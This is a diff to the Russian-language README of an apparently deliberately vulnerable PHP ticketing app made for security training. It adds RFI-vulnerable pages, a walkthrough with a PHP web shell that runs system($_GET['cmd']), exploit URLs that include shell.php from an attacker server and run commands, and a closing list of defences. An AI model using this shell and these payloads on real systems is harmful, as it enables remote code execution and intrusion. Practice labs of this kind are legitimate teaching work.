@@ -16,6 +16,12 @@
              - about.php
              - faq.php
              - contacts.php
+             - documents.php   ← RFI-уязвимость через параметр document
+      - document_templates/    ← шаблоны документов
+             - terms.php
+             - privacy.php
+             - refund.php
+             - rules.php
       - admin/
              * dashboard.php
              * add_event.php
@@ -47,6 +53,9 @@ orders (id, user_id, event_id, tickets_count, total_price, status).
 - IDOR (Insecure Direct Object Reference)
 - SSRF (Server-Side Request Forgery)
 - RFI (Remote File Inclusion)
+  - Страница с документами `/page.php?page=documents&document=http://attacker-server/shell.php`
+  - Отдельная страница `/include.php?file=http://attacker-server/shell.php`
+  - Локальный тест (без внешнего сервера): `/page.php?page=documents&document=../test_inclusion.php`
 - SQL - инъекция ради кайфа
 
 ### SQL инъекция
@@ -88,6 +97,52 @@ SQL-инъекция реализована в поиске событий на 
 2. Параметризованные запросы
 3. Библиотеки ORM
 4. Избегайте прямой конкатенации пользовательских данных в SQL-запросах
+
+### RFI (Remote File Inclusion)
+
+#### Уязвимость
+В проекте реализованы две RFI уязвимости:
+1. На странице документов в параметре `document`
+2. На отдельной странице `include.php` в параметре `file`
+
+Обе уязвимости позволяют включать произвольные PHP файлы с внешних серверов.
+
+#### Эксплуатация
+
+1. Настройте собственный веб-сервер с вредоносным PHP кодом, например:
+   ```php
+   <?php
+   echo "<div style='color:red'>RFI успешно выполнен!</div>";
+   system($_GET['cmd']); // Выполнение произвольных команд
+   phpinfo(); // Вывод информации о PHP
+   ?>
+   ```
+
+2. Сохраните этот код как `shell.php` и разместите его на публично доступном веб-сервере
+
+3. Эксплуатируйте уязвимость:
+   - Через страницу документов:
+     ```
+     http://localhost:8080/page.php?page=documents&document=http://ВАШ_СЕРВЕР/shell.php
+     ```
+   - Через отдельную страницу:
+     ```
+     http://localhost:8080/include.php?file=http://ВАШ_СЕРВЕР/shell.php
+     ```
+
+4. Для выполнения команд:
+   ```
+   http://localhost:8080/include.php?file=http://ВАШ_СЕРВЕР/shell.php&cmd=ls%20-la
+   ```
+
+
+
+#### Защита от RFI
+В реальных проектах всегда:
+1. Проверяйте и валидируйте все входные данные
+2. Избегайте использования пользовательского ввода в функциях включения файлов
+3. Используйте белый список разрешенных файлов/путей
+4. Отключите в PHP `allow_url_include` и по возможности `allow_url_fopen`
 
 ## Как развернуть
 
